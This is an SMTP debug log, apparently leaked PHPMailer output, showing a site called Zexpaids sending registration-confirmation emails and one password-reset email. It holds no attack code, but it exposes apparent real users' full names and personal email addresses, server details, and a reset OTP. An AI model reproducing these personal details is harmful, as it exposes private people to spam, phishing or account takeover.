+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<luisangelmanilla16@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Sun, 1 Mar 2026 00:33:40 +0000
+
+CLIENT -> SERVER: To: =?iso-8859-1?Q?Luis_=C3=81ngel_manilla_Hern=C3=A1ndez?= <luisangelmanilla16@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <DubxLoXyOG8zL9j8p4Tou18wJ1c2JNzvZN8N5FK8@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: Content-Transfer-Encoding: 8bit
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear Luis Ángel manilla Hernández,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1vwUke-0000000AKRh-3TD2
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Sun, 22 Mar 2026 11:50:16 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<mmm100689@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Sun, 22 Mar 2026 15:50:15 +0000
+
+CLIENT -> SERVER: To: =?iso-8859-1?B?0JzQvtGH0LDRgNC60L4g0JzQuNGF0LDQudC70L4g0JzQuNGF0LDQudC70L7QstC40Yc=?= <mmm100689@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <84ZyEVwWvHp6qz7xhlwrjYK2CXAnmuSvJQxqF2ofg@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: Content-Transfer-Encoding: 8bit
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear Мочарко Михайло Михайлович,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1w4L4C-0000000FZr7-0l54
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Sun, 22 Mar 2026 13:27:28 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<Timtech746@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Sun, 22 Mar 2026 17:27:28 +0000
+
+CLIENT -> SERVER: To: Chibueze Timothy <Timtech746@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <LYo0ByPxd2jwdEJPnnW4F1Po0msZ4u9MfO4r0JxHt4@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear Chibueze Timothy,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1w4MaG-0000000GdSe-2azN
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Thu, 26 Mar 2026 09:43:48 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<scornful.orca.daai@hidingmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Thu, 26 Mar 2026 13:43:48 +0000
+
+CLIENT -> SERVER: To: Oliva Kaan <scornful.orca.daai@hidingmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <CNETvMmRaIiqlxQGkm0yiymksCEvjleXR6w9MbVM@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear Oliva Kaan,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1w5l02-0000000ACLO-0k8D
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Fri, 10 Apr 2026 13:27:45 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<Chibuezetimothy43@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Fri, 10 Apr 2026 17:27:45 +0000
+
+CLIENT -> SERVER: To: Chibueze Timothy <Chibuezetimothy43@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <zrXYi8q71zS3SPm1SVyLo2puNPlqbkF0dhbv05dQWFo@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear Chibueze Timothy,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1wBFdx-00000007ejR-1aa2
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Fri, 10 Apr 2026 14:08:31 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<Chibuezetimothy43@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Fri, 10 Apr 2026 18:08:31 +0000
+
+CLIENT -> SERVER: To: Chibueze Timothy <Chibuezetimothy43@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Your Password Reset OTP - Zexpaids
+
+CLIENT -> SERVER: Message-ID: <yhG4POKtm7bZB0XSQSz1VjVjeT0eThlS7Emw5vqIc@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <div style='font-family:Arial,sans-serif;max-width:500px;margin:auto;'>
+
+CLIENT -> SERVER:                         <h2 style='color:#0d6efd;'>Password Reset Request</h2>
+
+CLIENT -> SERVER:                         <p>Dear <strong>Chibueze Timothy</strong>,</p>
+
+CLIENT -> SERVER:                         <p>We received a request to reset your password. Use the OTP below:</p>
+
+CLIENT -> SERVER:                         <div style='text-align:center;margin:30px 0;'>
+
+CLIENT -> SERVER:                             <span style='font-size:36px;font-weight:bold;letter-spacing:10px;
+
+CLIENT -> SERVER:                                          color:#0d6efd;border:2px dashed #0d6efd;
+
+CLIENT -> SERVER:                                          padding:12px 24px;border-radius:8px;'>
+
+CLIENT -> SERVER:                                 053284
+
+CLIENT -> SERVER:                             </span>
+
+CLIENT -> SERVER:                         </div>
+
+CLIENT -> SERVER:                         <p>This OTP is valid for <strong>10 minutes</strong> only.</p>
+
+CLIENT -> SERVER:                         <p>If you did not request this, please ignore this email.</p>
+
+CLIENT -> SERVER:                         <hr>
+
+CLIENT -> SERVER:                         <p style='font-size:12px;color:#888;'>Zexpaids Support Team</p>
+
+CLIENT -> SERVER:                     </div>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1wBGHP-000000084Uf-3ab7
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Wed, 15 Apr 2026 23:36:58 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<rickkbloomy@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Thu, 16 Apr 2026 03:36:58 +0000
+
+CLIENT -> SERVER: To: fghjhgfd <rickkbloomy@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <e2fHQVYR8vPaCpXUhKnonLIdOfm35cAOpjdmGZz9E@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear fghjhgfd,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1wDDXI-00000004eBW-3MMU
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Fri, 24 Apr 2026 03:35:36 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<maryannevergas@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Fri, 24 Apr 2026 07:35:36 +0000
+
+CLIENT -> SERVER: To: Maryanne Vergas <maryannevergas@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <fEKeoCevYsJRXvxoAGPsWwlsTFxR9AjDJrtkM5sJHDo@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear Maryanne Vergas,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1wGB4c-0000000A6K2-0vWG
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Fri, 24 Apr 2026 15:51:06 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<juangabrielduartebuitimea88@gmail.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Fri, 24 Apr 2026 19:51:06 +0000
+
+CLIENT -> SERVER: To: Juan Gabriel Duarte Buitimea <juangabrielduartebuitimea88@gmail.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <0dtHQuy3P25p1QCZafPb8PH1kQ2mh6ViTjgJ5sqdU@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear Juan Gabriel Duarte Buitimea,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
+CLIENT -> SERVER:                     <p>Thank you for joining us!</p>
+
+CLIENT -> SERVER:                 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: .
+
+SERVER -> CLIENT: 250 OK id=1wGMYO-0000000GSkF-2phv
+
+CLIENT -> SERVER: QUIT
+
+SERVER -> CLIENT: 221 s2.whitelabelclouds.com closing connection
+
+SERVER -> CLIENT: 220-s2.whitelabelclouds.com ESMTP Exim 4.99.1 #2 Thu, 30 Apr 2026 01:48:29 -0400 
+220-We do not authorize the use of this system to transport unsolicited, 
+220 and/or bulk e-mail.
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250-STARTTLS
+250 HELP
+
+CLIENT -> SERVER: STARTTLS
+
+SERVER -> CLIENT: 220 TLS go ahead
+
+CLIENT -> SERVER: EHLO zexpaids.com
+
+SERVER -> CLIENT: 250-s2.whitelabelclouds.com Hello zexpaids.com [163.61.188.9]
+250-SIZE 52428800
+250-LIMITS MAILMAX=1000 RCPTMAX=50000
+250-8BITMIME
+250-PIPELINING
+250-PIPECONNECT
+250-AUTH PLAIN LOGIN
+250 HELP
+
+CLIENT -> SERVER: AUTH LOGIN
+
+SERVER -> CLIENT: 334 VXNlcm5hbWU6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 334 UGFzc3dvcmQ6
+
+CLIENT -> SERVER: [credentials hidden]
+SERVER -> CLIENT: 235 Authentication succeeded
+
+CLIENT -> SERVER: MAIL FROM:<support@zexpaids.com>
+
+SERVER -> CLIENT: 250 OK
+
+CLIENT -> SERVER: RCPT TO:<kphzryb7sq@ruutukf.com>
+
+SERVER -> CLIENT: 250 Accepted
+
+CLIENT -> SERVER: DATA
+
+SERVER -> CLIENT: 354 Enter message, ending with "." on a line by itself
+
+CLIENT -> SERVER: Date: Thu, 30 Apr 2026 05:48:29 +0000
+
+CLIENT -> SERVER: To: john smith <kphzryb7sq@ruutukf.com>
+
+CLIENT -> SERVER: From: Zexpaids Support <support@zexpaids.com>
+
+CLIENT -> SERVER: Subject: Registration Successful
+
+CLIENT -> SERVER: Message-ID: <plFzXWDiOwNuX0xNwF0QQV75x6Ms0ER8H4sSqTvyG7s@zexpaids.com>
+
+CLIENT -> SERVER: X-Mailer: PHPMailer 6.10.0 (https://github.com/PHPMailer/PHPMailer)
+
+CLIENT -> SERVER: MIME-Version: 1.0
+
+CLIENT -> SERVER: Content-Type: text/html; charset=iso-8859-1
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER: 
+
+CLIENT -> SERVER:                     <h1>Welcome to Our Service!</h1>
+
+CLIENT -> SERVER:                     <p>Dear john smith,</p>
+
+CLIENT -> SERVER:                     <p>Your registration was successful. You can now log in to your account.</p>
+
